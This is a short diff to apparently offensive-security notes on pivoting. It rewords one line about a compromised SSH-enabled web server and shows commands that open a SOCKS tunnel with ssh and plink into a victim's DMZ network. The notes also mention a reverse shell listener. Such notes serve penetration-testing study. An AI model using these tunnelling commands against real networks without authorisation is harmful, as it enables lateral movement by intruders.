@@ -19,7 +19,7 @@ For reverse shell listenner
 SSH server as remote tunnel server
 
 ### For Linux victim
-To tunnel all incoming traffic to any host in the DMZ network, through the compromised web server.
+To tunnel all incoming traffic to any host in the DMZ network, through the compromised SSHd-enabled web server.
 * `ssh -D <local proxy port> -p <remote port> <target>`
 * `plink.exe -D 1337 -p 22 SSH-attacker`
 * Need [proxy chains](https://github.com/lethanhtung01011980/Notes/wiki/Proxychains)
